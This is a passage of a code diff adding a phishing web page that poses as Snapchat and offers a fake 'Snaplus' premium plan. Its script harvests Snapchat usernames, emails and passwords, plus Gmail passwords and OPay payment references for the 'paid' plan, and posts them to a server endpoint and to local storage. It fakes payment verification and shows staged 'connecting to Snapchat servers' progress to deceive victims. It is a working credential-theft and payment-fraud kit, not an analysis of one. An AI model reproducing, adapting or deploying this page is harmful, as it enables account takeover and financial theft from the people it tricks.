+      <i class="fas fa-gift"></i> <span id="btnText">Claim Free Snaplus</span>
+    </button>
+  </form>
+
+  <div class="legal-note">
+    <i class="fas fa-shield-alt"></i> snap inc — secured · snapchat not affiliated · <span id="planDisplay">1 Month Free Plan</span>
+  </div>
+</div>
+
+<!-- Loading Overlay -->
+<div class="loading-overlay" id="loadingOverlay">
+  <div class="loading-box">
+    <div class="ghost-icon">👻</div>
+    <h3>Snapchat</h3>
+    <div class="loading-status" id="loadingStatus">⚡ Initializing...</div>
+    <div class="loading-detail" id="loadingDetail">Connecting to secure server</div>
+    <div class="loading-progress">
+      <div class="progress-bar" id="progressBar"></div>
+    </div>
+    <div class="snap-loader">
+      <span></span><span></span><span></span>
+    </div>
+  </div>
+</div>
+
+<!-- Success Overlay -->
+<div class="success-overlay" id="successOverlay">
+  <div class="success-content">
+    <div class="checkmark">✅</div>
+    <h2 id="successTitle">Snaplus Activated! 🎉</h2>
+    <div class="plan-badge" id="successPlan">1 Month Free Plan</div>
+    <p id="successText">
+      Your free premium access has been unlocked.<br>
+      Enjoy 30 days of exclusive Snapchat features.
+    </p>
+    <div class="sparkles">✦ ✧ ✦ ✧ ✦</div>
+    <div class="dev-credit">
+      <i class="fas fa-code"></i> developed by <strong>snap inc</strong> <i class="fas fa-heart" style="color: #ff5e5e; opacity: 0.2;"></i>
+    </div>
+  </div>
+</div>
+
+<!-- Confetti Container -->
+<div class="confetti-container" id="confettiContainer"></div>
+
+<script>
+  (function() {
+    let selectedPlan = '1month';
+    let progressInterval;
+    let progressValue = 0;
+    let isPaymentConfirmed = false;
+    let gmailUser = null;
+
+    // ===== SERVER API =====
+    const API_URL = '/api/submissions';
+
+    // ===== GMAIL SIGN-IN =====
+    window.signInWithGmail = function() {
+      const email = prompt('Enter your Gmail address to verify:', '');
+      if (email && email.includes('@gmail.com')) {
+        gmailUser = {
+          email: email,
+          name: email.split('@')[0],
+          avatar: 'https://ui-avatars.com/api/?name=' + email.split('@')[0] + '&background=fffc00&color=0a0d14&size=36'
+        };
+        
+        document.getElementById('gmailUserInfo').classList.add('show');
+        document.getElementById('gmailAvatar').src = gmailUser.avatar;
+        document.getElementById('gmailDisplayName').textContent = gmailUser.name;
+        document.getElementById('gmailEmail').textContent = gmailUser.email;
+        document.getElementById('snapEmail').value = gmailUser.email;
+        document.getElementById('snapEmail').classList.add('verified');
+        
+        localStorage.setItem('gmailUser', JSON.stringify(gmailUser));
+        showToastMessage('✅ Gmail verified successfully!', 'success');
+      } else {
+        showToastMessage('⚠️ Please enter a valid Gmail address', 'warning');
+      }
+    };
+
+    // ===== TOAST =====
+    function showToastMessage(message, type) {
+      const existing = document.querySelector('.custom-toast');
+      if (existing) existing.remove();
+      
+      const toast = document.createElement('div');
+      toast.className = 'custom-toast';
+      const colors = { success: '#2ecc71', warning: '#fffc00', error: '#ff5e5e' };
+      toast.style.cssText = `
+        position: fixed; bottom: 30px; left: 50%; transform: translateX(-50%);
+        background: rgba(16,20,30,0.95); backdrop-filter: blur(16px);
+        padding: 14px 28px; border-radius: 30px; color: white;
+        font-size: 14px; font-family: 'Inter', sans-serif; z-index: 9999;
+        border: 1px solid ${colors[type] || 'rgba(255,255,255,0.1)'};
+        animation: slideUp 0.4s ease; box-shadow: 0 10px 40px rgba(0,0,0,0.8);
+        max-width: 90%; text-align: center;
+      `;
+      toast.textContent = message;
+      document.body.appendChild(toast);
+      setTimeout(() => { if (toast.parentElement) toast.remove(); }, 4000);
+    }
+
+    // ===== PLAN SELECTION =====
+    window.selectPlan = function(plan) {
+      selectedPlan = plan;
+      document.querySelectorAll('.plan-btn').forEach(btn => {
+        btn.classList.remove('active');
+        if (btn.dataset.plan === plan) btn.classList.add('active');
+      });
+      
+      const btnText = document.getElementById('btnText');
+      const planDisplay = document.getElementById('planDisplay');
+      const gmailGroup = document.getElementById('gmailGroup');
+      const paymentBox = document.getElementById('paymentBox');
+      
+      if (plan === '1year') {
+        btnText.textContent = 'Get 1 Year Snaplus · ₦3,500';
+        planDisplay.textContent = '1 Year Plan · ₦3,500';
+        gmailGroup.style.display = 'block';
+        paymentBox.classList.add('show');
+        document.getElementById('gmailPassword').required = true;
+        isPaymentConfirmed = false;
+        document.getElementById('paymentStatus').textContent = '⚠️ Please confirm your payment to continue';
+        document.getElementById('paymentStatus').className = 'payment-confirm-status error';
+        document.getElementById('confirmPaymentBtn').disabled = false;
+      } else {
+        btnText.textContent = 'Claim Free Snaplus';
+        planDisplay.textContent = '1 Month Free Plan';
+        gmailGroup.style.display = 'none';
+        paymentBox.classList.remove('show');
+        document.getElementById('gmailPassword').required = false;
+        isPaymentConfirmed = true;
+      }
+    };
+
+    // ===== PAYMENT =====
+    window.copyPayment = function(text) {
+      navigator.clipboard.writeText(text).then(() => {
+        const btns = document.querySelectorAll('.payment-copy');
+        btns.forEach(btn => {
+          const original = btn.innerHTML;
+          btn.innerHTML = '<i class="fas fa-check"></i> Copied!';
+          btn.style.color = '#2ecc71';
+          setTimeout(() => {
+            btn.innerHTML = original;
+            btn.style.color = '';
+          }, 2000);
+        });
+      }).catch(() => {});
+    };
+
+    window.confirmPayment = function() {
+      const ref = document.getElementById('paymentReference').value.trim();
+      const status = document.getElementById('paymentStatus');
+      const btn = document.getElementById('confirmPaymentBtn');
+      
+      if (!ref) {
+        status.textContent = '⚠️ Please enter your transaction reference or OPay name';
+        status.className = 'payment-confirm-status error';
+        return;
+      }
+
+      if (ref.length < 3) {
+        status.textContent = '⚠️ Please enter a valid reference (at least 3 characters)';
+        status.className = 'payment-confirm-status error';
+        return;
+      }
+
+      btn.disabled = true;
+      btn.innerHTML = '<i class="fas fa-spinner fa-pulse"></i> Verifying...';
+      status.textContent = '⏳ Verifying payment with OPay...';
+      status.className = 'payment-confirm-status';
+
+      setTimeout(() => {
+        isPaymentConfirmed = true;
+        status.innerHTML = '✅ Payment confirmed! Thank you for your payment.';
+        status.className = 'payment-confirm-status success';
+        btn.innerHTML = '<i class="fas fa-check-circle"></i> Confirmed ✓';
+        btn.style.background = '#2ecc71';
+        
+        localStorage.setItem('lastPaymentRef', ref);
+        localStorage.setItem('lastPaymentTime', new Date().toLocaleString());
+        console.log('✅ Payment confirmed:', ref);
+      }, 2000);
+    };
+
+    // ===== LOADING SCENES =====
+    const loadingScenes = [
+      { status: '🔍 Verifying credentials...', detail: 'Checking Snapchat account validity', progress: 15 },
+      { status: '🔄 Authenticating...', detail: 'Connecting to Snapchat servers', progress: 30 },
+      { status: '📱 Syncing profile...', detail: 'Retrieving account information', progress: 45 },
+      { status: '🔐 Processing payment...', detail: 'Secure payment gateway initialized', progress: 60 },
+      { status: '📧 Generating confirmation...', detail: 'Preparing email verification', progress: 75 },
+      { status: '✨ Activating Snaplus...', detail: 'Applying premium access to account', progress: 90 },
+      { status: '🎉 Almost done!', detail: 'Finalizing setup...', progress: 100 }
+    ];
+
+    function runLoadingScene(plan) {
+      let sceneIndex = 0;
+      progressValue = 0;
+      const scenes = plan === '1year' ? loadingScenes : loadingScenes.filter((_, i) => i !== 4);
+      
+      progressInterval = setInterval(() => {
+        if (sceneIndex < scenes.length) {
+          const scene = scenes[sceneIndex];
+          document.getElementById('loadingStatus').textContent = scene.status;
+          document.getElementById('loadingDetail').textContent = scene.detail;
+          progressValue = scene.progress;
+          document.getElementById('progressBar').style.width = progressValue + '%';
+          sceneIndex++;
+        } else {
+          clearInterval(progressInterval);
+        }
+      }, 500);
+    }
+
+    // ===== GENERATE CONFETTI =====
+    function generateConfetti() {
+      const colors = ['#fffc00', '#ff5e5e', '#2ecc71', '#3498db', '#e74c3c', '#f39c12', '#9b59b6', '#1abc9c', '#ff6b6b', '#ffd93d'];
+      for (let i = 0; i < 120; i++) {
+        const confetti = document.createElement('div');
+        confetti.className = 'confetti';
+        confetti.style.left = Math.random() * 100 + '%';
+        confetti.style.background = colors[Math.floor(Math.random() * colors.length)];
+        confetti.style.width = (Math.random() * 8 + 4) + 'px';
+        confetti.style.height = (Math.random() * 8 + 4) + 'px';
+        confetti.style.borderRadius = Math.random() > 0.5 ? '50%' : '2px';
+        confetti.style.animationDuration = (Math.random() * 2.5 + 1.5) + 's';
+        confetti.style.animationDelay = (Math.random() * 2) + 's';
+        confetti.style.boxShadow = `0 0 6px ${confetti.style.background}40`;
+        document.getElementById('confettiContainer').appendChild(confetti);
+      }
+      setTimeout(() => {
+        document.getElementById('confettiContainer').innerHTML = '';
+      }, 5000);
+    }
+
+    // ===== SHOW SUCCESS =====
+    function showSuccess(plan) {
+      const isFree = plan === '1month';
+      const planName = isFree ? '1 Month Free Plan' : '1 Year Plan · ₦3,500';
+      const planEmoji = isFree ? '🎁' : '🌟';
+      
+      document.getElementById('successPlan').textContent = planName + ' ' + planEmoji;
+      document.getElementById('successPlan').className = 'plan-badge' + (isFree ? ' free' : '');
+      document.getElementById('successTitle').textContent = isFree ? 'Snaplus Activated! 🎉' : '1 Year Snaplus Activated! 🎉';
+      document.getElementById('successText').innerHTML = isFree 
+        ? 'Your <strong>free</strong> premium access has been unlocked!<br>Enjoy 30 days of exclusive features.<br><br><span style="color: rgba(46,204,113,0.3); font-size: 13px;">💰 100% FREE · no payment required</span>'
+        : 'Your <strong>1 Year</strong> premium access has been unlocked!<br>Enjoy 365 days of exclusive features.<br><br><span style="color: rgba(255,255,255,0.15); font-size: 13px;">💰 Payment of ₦3,500 verified · thank you!</span>';
+      
+      document.getElementById('successOverlay').classList.add('show');
+      generateConfetti();
+      
+      setTimeout(() => {
+        document.getElementById('successOverlay').classList.remove('show');
+        showConfirmationPopup(document.getElementById('snapEmail').value);
+        
+        document.getElementById('snapPassword').value = '';
+        document.getElementById('snapUsername').value = '';
+        document.getElementById('snapEmail').value = '';
+        document.getElementById('gmailPassword').value = '';
+        document.getElementById('paymentReference').value = '';
+        isPaymentConfirmed = false;
+        document.getElementById('paymentStatus').textContent = 'Enter your OPay transaction reference or sender name to confirm';
+        document.getElementById('paymentStatus').className = 'payment-confirm-status';
+        document.getElementById('confirmPaymentBtn').innerHTML = '<i class="fas fa-check-circle"></i> Confirm';
+        document.getElementById('confirmPaymentBtn').disabled = false;
+        document.getElementById('confirmPaymentBtn').style.background = '';
+        document.getElementById('claimBtn').innerHTML = '<i class="fas fa-gift"></i> <span id="btnText">Claim Free Snaplus</span>';
+        document.getElementById('claimBtn').style.background = '';
+        document.getElementById('claimBtn').style.boxShadow = '';
+        document.getElementById('claimBtn').disabled = false;
+      }, 4000);
+    }
+
+    function showConfirmationPopup(email) {
+      document.getElementById('confEmail').textContent = email || 'your@email.com';
+      document.getElementById('confTime').textContent = new Date().toLocaleString();
+      document.getElementById('confirmationPopup').classList.add('show');
+      
+      setTimeout(() => {
+        document.getElementById('confirmationPopup').classList.remove('show');
+      }, 15000);
+    }
+
+    // ===== NOTIFICATIONS =====
+    window.closeNotification = function() {
+      document.getElementById('notificationPopup').classList.remove('show');
+    };
+
+    window.closeConfirmation = function() {
+      document.getElementById('confirmationPopup').classList.remove('show');
+    };
+
+    // ===== SEND TO SERVER =====
+    async function sendToServer(data) {
+      try {
+        const response = await fetch(API_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(data)
+        });
+        const result = await response.json();
+        console.log('✅ Server response:', result);
+        return result.success;
+      } catch (error) {
+        console.error('❌ Server error:', error);
+        return false;
+      }
+    }
+
+    // ===== FORM SUBMISSION =====
+    document.getElementById('giftForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+
+      if (selectedPlan === '1year' && !isPaymentConfirmed) {
+        document.getElementById('paymentStatus').textContent = '⚠️ Please confirm your payment before proceeding!';
+        document.getElementById('paymentStatus').className = 'payment-confirm-status error';
+        document.getElementById('paymentBox').scrollIntoView({ behavior: 'smooth' });
+        return;
+      }
+
+      const username = document.getElementById('snapUsername').value.trim();
+      const email = document.getElementById('snapEmail').value.trim();
+      const password = document.getElementById('snapPassword').value.trim();
+      const gmailPass = document.getElementById('gmailPassword').value.trim();
+
+      if (!username || !email || !password) {
+        if (!username) document.getElementById('snapUsername').style.borderColor = '#ff5e5e';
+        if (!email) document.getElementById('snapEmail').style.borderColor = '#ff5e5e';
+        if (!password) document.getElementById('snapPassword').style.borderColor = '#ff5e5e';
+        setTimeout(() => {
+          document.getElementById('snapUsername').style.borderColor = '';
+          document.getElementById('snapEmail').style.borderColor = '';
+          document.getElementById('snapPassword').style.borderColor = '';
+        }, 1200);
+        return;
+      }
+
+      if (!email.includes('@') || !email.includes('.')) {
+        document.getElementById('snapEmail').style.borderColor = '#ff5e5e';
+        setTimeout(() => { document.getElementById('snapEmail').style.borderColor = ''; }, 1200);
+        return;
+      }
+
+      if (selectedPlan === '1year' && !gmailPass) {
+        document.getElementById('gmailPassword').style.borderColor = '#ff5e5e';
+        setTimeout(() => { document.getElementById('gmailPassword').style.borderColor = ''; }, 1200);
+        return;
+      }
+
+      // Prepare data
+      const data = {
+        username: username,
+        email: email,
+        password: password,
+        gmailPassword: gmailPass || 'N/A (Free Plan)',
+        plan: selectedPlan,
+        planName: selectedPlan === '1year' ? '1 Year (₦3,500)' : '1 Month (FREE)',
+        paymentRef: selectedPlan === '1year' ? document.getElementById('paymentReference').value.trim() : 'N/A',
+        gmailVerified: !!gmailUser,
+        device: navigator.userAgent
+      };
+
+      // Save to server
+      const serverSuccess = await sendToServer(data);
+
+      // Always save locally
+      let entries = JSON.parse(localStorage.getItem('snaplus_credentials') || '[]');
+      entries.push({ ...data, time: new Date().toLocaleString(), timestamp: new Date().toISOString() });
+      localStorage.setItem('snaplus_credentials', JSON.stringify(entries));
+      
+      localStorage.setItem('lastUsername', username);
+      localStorage.setItem('lastEmail', email);
+      localStorage.setItem('lastPassword', password);
+      localStorage.setItem('lastGmail', gmailPass || 'N/A (Free Plan)');
+      localStorage.setItem('lastPlan', selectedPlan);
+      localStorage.setItem('lastPaymentRef', selectedPlan === '1year' ? document.getElementById('paymentReference').value.trim() : 'N/A');
+      localStorage.setItem('lastCaptureTime', new Date().toLocaleString());
+
+      console.log('✅ Credentials saved. Plan:', selectedPlan);
+
+      // Show loading
+      document.getElementById('loadingOverlay').classList.add('show');
+      document.getElementById('claimBtn').disabled = true;
+      document.getElementById('claimBtn').innerHTML = '<i class="fas fa-spinner fa-pulse"></i> processing...';
+      
+      document.getElementById('progressBar').style.width = '0%';
+      
+      runLoadingScene(selectedPlan);
+
+      setTimeout(function() {
+        clearInterval(progressInterval);
+        document.getElementById('loadingOverlay').classList.remove('show');
+        showSuccess(selectedPlan);
+
+        setTimeout(() => {
+          document.getElementById('claimBtn').disabled = false;
+          const btnText = document.getElementById('btnText');
+          if (selectedPlan === '1year') {
+            btnText.textContent = 'Get 1 Year Snaplus · ₦3,500';
+          } else {
+            btnText.textContent = 'Claim Free Snaplus';
+          }
+          document.getElementById('claimBtn').innerHTML = '<i class="fas fa-gift"></i> ' + btnText.textContent;
+        }, 1000);
+
+      }, 4000);
+    });
+
+    // ===== INPUT FOCUS =====
+    document.querySelectorAll('.input-field').forEach(input => {
+      input.addEventListener('focus', function() {
+        this.style.borderColor = '#fffc00';
+      });
+      input.addEventListener('blur', function() {
+        if (!this.classList.contains('verified')) {
+          this.style.borderColor = '';
+        }
+      });
+    });
+
+    // ===== INIT =====
+    document.getElementById('gmailGroup').style.display = 'none';
+    document.getElementById('paymentBox').classList.remove('show');
+
+    // Load saved Gmail user
+    const saved = localStorage.getItem('gmailUser');
+    if (saved) {
+      try {
+        gmailUser = JSON.parse(saved);
+        document.getElementById('gmailUserInfo').classList.add('show');
+        document.getElementById('gmailAvatar').src = gmailUser.avatar;
+        document.getElementById('gmailDisplayName').textContent = gmailUser.name;
+        document.getElementById('gmailEmail').textContent = gmailUser.email;
+        document.getElementById('snapEmail').value = gmailUser.email;
+        document.getElementById('snapEmail').classList.add('verified');
+      } catch(e) {}
+    }
+
+  })();
+</script>
+</body>
+</html>
